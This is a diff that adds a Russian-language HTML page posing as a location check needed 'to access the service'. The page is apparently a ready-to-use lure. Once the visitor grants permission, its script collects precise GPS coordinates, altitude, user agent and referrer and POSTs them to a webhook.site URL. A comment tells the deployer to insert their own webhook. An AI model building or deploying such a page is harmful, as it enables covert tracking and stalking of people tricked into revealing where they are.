@@ -1,0 +1,114 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Проверка местоположения</title>
+    <style>
+        *{margin:0;padding:0;box-sizing:border-box}
+        body{
+            font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',sans-serif;
+            background:linear-gradient(135deg,#667eea 0%,#764ba2 100%);
+            min-height:100vh;
+            display:flex;align-items:center;justify-content:center;
+            color:white;
+        }
+        .card{
+            background:rgba(255,255,255,0.15);
+            backdrop-filter:blur(20px);
+            padding:40px;border-radius:25px;text-align:center;
+            box-shadow:0 25px 50px rgba(0,0,0,0.2);
+            max-width:450px;width:90%;
+        }
+        h1{font-size:2.5em;margin-bottom:20px}
+        p{font-size:1.1em;margin-bottom:30px;opacity:0.95}
+        button{
+            background:#ff6b6b;color:white;border:none;
+            padding:18px 40px;font-size:1.2em;
+            border-radius:50px;cursor:pointer;
+            transition:all 0.3s;width:100%;margin-bottom:25px;
+        }
+        button:hover{background:#ff5252;transform:translateY(-3px)}
+        button:disabled{background:#666;cursor:not-allowed}
+        #status{
+            min-height:70px;font-size:1.1em;
+            padding:15px;background:rgba(255,255,255,0.1);
+            border-radius:15px;
+        }
+        .success{color:#4ecdc4}
+        .loading{color:#ffd93d}
+        .error{color:#ff6b6b}
+    </style>
+</head>
+<body>
+    <div class="card">
+        <h1>🌍 Геолокация</h1>
+        <p>Для доступа к сервису необходимо определить ваше местоположение</p>
+        <button id="btn" onclick="getLocation()">📡 Определить местоположение</button>
+        <div id="status"></div>
+    </div>
+
+    <script>
+        // 🔥 ВСТАВЬ СВОЙ WEBHOOK URL ЗДЕСЬ
+        const WEBHOOK_URL = 'https://webhook.site/9f8e2d4c-1234-5678-9abc-def012345678';
+        
+        const btn = document.getElementById('btn');
+        const status = document.getElementById('status');
+        
+        function getLocation() {
+            btn.disabled = true;
+            btn.textContent = 'Определяем координаты...';
+            status.textContent = 'Запрос разрешения...';
+            status.className = 'loading';
+            
+            navigator.geolocation.getCurrentPosition(
+                sendData,
+                error => {
+                    status.textContent = 'Ошибка: ' + {
+                        1: 'Доступ запрещён',
+                        2: 'Местоположение недоступно',
+                        3: 'Таймаут'
+                    }[error.code] || error.message;
+                    status.className = 'error';
+                    btn.disabled = false;
+                    btn.textContent = 'Повторить';
+                },
+                {enableHighAccuracy: true, timeout: 10000, maximumAge: 0}
+            );
+        }
+        
+        function sendData(position) {
+            status.textContent = 'Отправляем данные...';
+            
+            const data = {
+                latitude: position.coords.latitude,
+                longitude: position.coords.longitude,
+                accuracy: Math.round(position.coords.accuracy),
+                altitude: position.coords.altitude || 'N/A',
+                timestamp: new Date().toISOString(),
+                userAgent: navigator.userAgent.slice(0, 100),
+                referrer: document.referrer || window.location.href
+            };
+            
+            fetch(WEBHOOK_URL, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify(data)
+            })
+            .then(() => {
+                status.innerHTML = `
+                    ✅ <strong>Готово!</strong><br>
+                    Широта: ${data.latitude}<br>
+                    Долгота: ${data.longitude}<br>
+                    Точность: ${data.accuracy}м
+                `;
+                status.className = 'success';
+            })
+            .catch(() => {
+                status.innerHTML = '✅ Данные отправлены!';
+                status.className = 'success';
+            });
+        }
+    </script>
+</body>
+</html>
